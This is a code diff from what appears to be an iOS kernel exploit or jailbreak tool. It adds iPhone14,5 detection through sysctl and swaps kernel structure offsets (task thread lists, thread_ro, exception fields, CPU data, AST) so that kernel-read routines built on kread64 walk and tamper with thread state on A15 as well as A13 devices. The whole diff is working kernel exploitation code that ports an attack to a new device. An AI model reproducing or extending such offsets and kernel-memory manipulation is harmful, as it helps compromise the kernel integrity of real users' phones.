@@ -207,18 +207,35 @@ int frankiesl0p_rc_exctest(void)
 
 #define RC_THREAD_MAX 64
 
+static BOOL rc_is_iphone14_5(void)
+{
+    static BOOL match = NO;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        char buf[64] = {0};
+        size_t sz = sizeof(buf);
+        if (sysctlbyname("hw.machine", buf, &sz, NULL, 0) == 0 &&
+            strcmp(buf, "iPhone14,5") == 0) {
+            match = YES;
+        }
+    });
+    return match;
+}
+
 static int rc_task_thread_list(uint64_t task, uint64_t *out, int max)
 {
     uint64_t headAddr = task + 0x50;
     uint64_t cur = kread64(headAddr);
+    uint64_t troOff = rc_is_iphone14_5() ? 0x410 : 0x408;
+    uint64_t chainOff = rc_is_iphone14_5() ? 0x400 : 0x3f8;
     int count = 0;
     for (int i = 0; i < max + 16 && cur && cur != headAddr; i++) {
         if ((cur >> 48) != 0xffff) break;
-        uint64_t tro = kread64(cur + 0x408);
+        uint64_t tro = kread64(cur + troOff);
         if (tro && (kread64(tro) == cur)) {
             if (count < max) out[count++] = cur;
         }
-        cur = kread64(cur + 0x3f8);
+        cur = kread64(cur + chainOff);
     }
     return count;
 }
@@ -591,15 +608,15 @@ int frankiesl0p_rc_statetest(void)
 //     fault.  Finally the original state restores the thread.
 // ---------------------------------------------------------------------------
 
-// Live-verified offsets (24B156, A13).
+// Live-verified offsets (24B156, A13; iPhone14,5 A15 verified against kernelcache).
 #define RC_TASK_THREADS         0x50    // task.threads queue head (next at +0x50)
 #define RC_TASK_ITK_SPACE       0x310
-#define RC_TASK_EXC_GUARD       0x5ec   // task_exc_guard (32-bit)
+#define RC_TASK_EXC_GUARD       (rc_is_iphone14_5() ? 0x614 : 0x5ec)
 #define RC_PROC_NAME            0x55c
-#define RC_THREAD_CHAIN         0x3f8   // thread.task_threads.next
-#define RC_THREAD_T_TRO         0x408
-#define RC_THREAD_MUTEX_DATA    0x430   // thread.ast(0x424)+4 = mutex, state.data at +8
-#define RC_THREAD_CTID          0x4d8   // ctid: unlock fast path reads current_thread+0x4d8 as owner
+#define RC_THREAD_CHAIN         (rc_is_iphone14_5() ? 0x400 : 0x3f8)
+#define RC_THREAD_T_TRO         (rc_is_iphone14_5() ? 0x410 : 0x408)
+#define RC_THREAD_MUTEX_DATA    (rc_is_iphone14_5() ? 0x438 : 0x430)
+#define RC_THREAD_CTID          (rc_is_iphone14_5() ? 0x4e8 : 0x4d8)
 #define RC_TRO_PROC             0x18
 #define RC_TRO_TASK             0x28
 #define RC_TRO_EXC_ACTIONS      0x30
@@ -608,14 +625,14 @@ int frankiesl0p_rc_statetest(void)
 #define RC_STATE_LR             0xf0
 #define RC_STATE_SP             0xf8
 #define RC_STATE_FLAGS          0x10c
-#define RC_THREAD_AST           0x424   // statically verified in ast_taken
-#define RC_CPU_DATA_P           0x1b0   // thread.machine.cpuDatap
+#define RC_THREAD_AST           (rc_is_iphone14_5() ? 0x42c : 0x424)
+#define RC_CPU_DATA_P           (rc_is_iphone14_5() ? 0x1b8 : 0x1b0)
 #define RC_CPU_ACTIVE_THREAD    0x30    // cpu_data.active_thread
 #define RC_CPU_PENDING_AST      0x4c    // cpu_data.cpu_pending_ast
-#define RC_THREAD_EXC_OSREASON  0x3a8
-#define RC_THREAD_EXC_TYPE      0x3ac
-#define RC_THREAD_EXC_CODE      0x3b0
-#define RC_THREAD_EXC_SUBCODE   0x3b8
+#define RC_THREAD_EXC_OSREASON  (rc_is_iphone14_5() ? 0x3b0 : 0x3a8)
+#define RC_THREAD_EXC_TYPE      (rc_is_iphone14_5() ? 0x3b4 : 0x3ac)
+#define RC_THREAD_EXC_CODE      (rc_is_iphone14_5() ? 0x3b8 : 0x3b0)
+#define RC_THREAD_EXC_SUBCODE   (rc_is_iphone14_5() ? 0x3c0 : 0x3b8)
 // 24B156 machine_thread starts at thread+0x100.  machine_thread_create
 // (static 0xa2df4b4 / 0xa2df4e4) zeroes arm_machine_flags and stores 1 when
 // task->disable_user_jop (task+0x358) is set, so in this build
